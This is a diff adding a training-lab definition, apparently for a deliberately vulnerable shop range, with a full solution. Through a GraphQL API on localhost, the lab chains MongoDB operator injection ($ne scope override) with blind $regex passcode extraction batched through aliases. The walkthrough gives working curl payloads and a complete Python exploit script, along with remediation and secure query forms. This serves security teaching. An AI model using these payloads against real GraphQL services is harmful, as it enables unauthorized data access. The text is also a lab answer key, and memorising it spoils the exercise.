@@ -1,0 +1,147 @@
+# GQL-INS-02: The private registry. Lab data for the NoSQLi Range academy.
+id: GQL-INS-02
+order: 69
+title: The private registry
+category: graphql-api
+technique: blind
+api: graphql
+api_entry: http://127.0.0.1:8680/graphql/hub (introspection on, batches)
+difficulty: Insane
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-639
+  - CWE-204
+chain_techniques:
+- operator
+- blind
+summary: 'A chain from the gift registry page: its script uses registries(search), and the schema has a where: JSON argument spread
+  after the public scope; registryUnlock takes the passcode as JSON, so aliases of $regex questions recover it; the registry page then
+  opens with the passcode and shows the gift-card fund.'
+scenario: 'The gift registry (footer: Gift registry) lists public registries; private ones open with the passcode on the invitation
+  card. A private wedding registry holds a large honeymoon gift-card fund.'
+objective: Open the private registry and read its gift-card fund's redeem code.
+application:
+  feature: Gift registry page and the hub API (registries, registryUnlock)
+  route: 'Start from the shop: finding the way in is part of the lab'
+  vulnerable_parameter: where (registries) and passcode (registryUnlock)
+  other_parameters:
+  - search
+  - id
+  query_context: 'registries.find({ visibility: "public", ...where }) and registries.findOne({ id, passcode })'
+  start: /
+query:
+  vulnerable: |-
+    db.registries.find({ visibility: "public", ...{ visibility: { $ne: "public" } } })
+    db.registries.findOne({ id: "REG-7731", passcode: { $regex: "^K" } })
+  secure: |-
+    db.registries.find({ event: { $eq: "Wedding" }, visibility: "public" })
+    db.registries.findOne({ id: { $eq: "REG-7731" } })   // then a constant-time passcode compare
+learning_objectives:
+- Read a page's script to find the API it calls, then read the schema.
+- Use an unused argument to override a scope.
+- Extract a passcode with aliases and a boolean oracle.
+prerequisites:
+- GQL-01 and GQL-03 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: (none)
+  password: (none)
+  role: 'Any visitor: no account is needed'
+completion:
+  rule: target_documents_returned
+  condition: The registry page showed the private registry's gift-card fund.
+  evidence: The shop reports the registry whose fund it showed; the validator compares it with the private registry.
+reset:
+  procedure: Rebuilds nm2_lab_gqlins02 with a new passcode and redeem code. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/graphql-hub.js (region NM2:GQL-INS-02 secure, registries, registryUnlock)
+  summary: where takes event only, as text compared with $eq, with the public scope set last; the passcode is an 8-character string
+    compared in the shop.
+code:
+  region: NM2:GQL-INS-02
+  vulnerable: services/shop/src/vulnerable/gqlins02-registry-where.js
+  secure: services/shop/src/features/graphql-hub.js
+source_to_sink:
+- 'Way in: footer > Gift registry (/registry); /static/js/registry.js calls POST /graphql/hub with registries(search) and registryUnlock.'
+- 'Step 1 (operator, hub API): registries(where: {"visibility": {"$ne": "public"}}) lists the private registry and its id.'
+- 'Step 2 (blind, hub API): registryUnlock(id, passcode: {"$regex": …}) answers true or false; aliases ask 32 questions per request.'
+- 'Step 3 (page): /registry/<id>?passcode=… shows the gift-card fund''s redeem code.'
+root_cause: 'JSON arguments placed in queries as they are: one overrides the public scope, the other turns a passcode check into an
+  oracle.'
+remediation:
+- Remove internal arguments from public schemas, or type them.
+- Set scope fields last; compare passcodes in the application.
+- Limit checks per resolver execution, aliases included.
+hints:
+- The registry page's script talks to an API. Read that API's schema.
+- registries has an argument the page never sends.
+- 'registryUnlock''s passcode is JSON too: 32 aliases with $regex per character.'
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). The registry page''s script calls the hub API. Its schema shows where on registries:'
+    code: 'curl -s -H "Cookie: $C" -H ''Content-Type: application/json'' -d ''{"query": "{ __type(name: \"Query\") { fields { name args
+      { name type { name } } } } }"}'' http://127.0.0.1:8680/graphql/hub'
+  - text: 'List the registries that are not public:'
+    code: 'curl -s -H "Cookie: $C" -H ''Content-Type: application/json'' -d ''{"query": "query($w: JSON) { registries(where: $w) { id
+      couple private } }", "variables": {"w": {"visibility": {"$ne": "public"}}}}'' http://127.0.0.1:8680/graphql/hub'
+  - text: 'registryUnlock''s passcode is JSON: ask with $regex, many aliases per request:'
+    code: 'curl -s -H "Cookie: $C" -H ''Content-Type: application/json'' -d ''{"query": "query($a: JSON!, $b: JSON!) { a: registryUnlock(id:
+      \"REG-7731\", passcode: $a) b: registryUnlock(id: \"REG-7731\", passcode: $b) }", "variables": {"a": {"$regex": "^[A-M]"}, "b":
+      {"$regex": "^[N-Z]"}}}'' http://127.0.0.1:8680/graphql/hub'
+  - text: 'Open /registry/REG-7731?passcode=<code>: the fund''s redeem code is shown and the lab is solved; in the secure build where
+      is refused. The complete solution script:'
+    code: |-
+      # GQL-INS-02 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")  # the code alphabet (no I, O, 0 or 1)
+
+
+      def gql(query, variables=None, path="/graphql/hub"):
+          return s.post(SHOP + path, json={"query": query, "variables": variables or {}}).json()
+
+      # 1. the registry page lists public registries with registries(search); the schema also has where: JSON
+      print("registry page:", s.get(SHOP + "/registry").status_code)
+      d = gql("query($w: JSON) { registries(where: $w) { id couple private } }", {"w": {"visibility": {"$ne": "public"}}})
+      private = [r for r in (d.get("data") or {}).get("registries", []) if r["private"]]
+      if not private:
+          sys.exit("no private registry listed: " + str(d)[:300])
+      reg = private[0]["id"]
+      print(private)
+
+
+      def ask(patterns):  # 3. registryUnlock takes the passcode as a JSON value; aliases ask many questions at once
+          decl = ", ".join(f"$p{i}: JSON!" for i in range(len(patterns)))
+          fields = " ".join(f'a{i}: registryUnlock(id: "{reg}", passcode: $p{i})' for i in range(len(patterns)))
+          r = gql(f"query({decl}) {{ {fields} }}", {f"p{i}": {"$regex": p} for i, p in enumerate(patterns)})
+          return [r["data"][f"a{i}"] for i in range(len(patterns))]
+
+
+      code = ""
+      while len(code) < 8:
+          hits = [c for c, ok in zip(A, ask([f"^{code}{c}" for c in A])) if ok]
+          if not hits:
+              sys.exit(f"no character matched after {code!r}")
+          code += hits[0]
+      # 4. the registry page opens with the passcode and shows the gift-card fund
+      page = s.get(f"{SHOP}/registry/{reg}", params={"passcode": code}).text
+      redeem = re.search(r'id="fund-redeem">([^<]+)<', page)
+      print(reg, code, redeem.group(1) if redeem else "-")
+      if not redeem:
+          sys.exit("the fund was not shown")
+database_notes: 'The spread replaces visibility; { $ne: "public" } selects the private registry. Each alias is a separate findOne, so
+  one request asks 32 questions.'
+regression_test: tests/e2e/test_labs.py::test_exploit[GQL-INS-02-vulnerable]
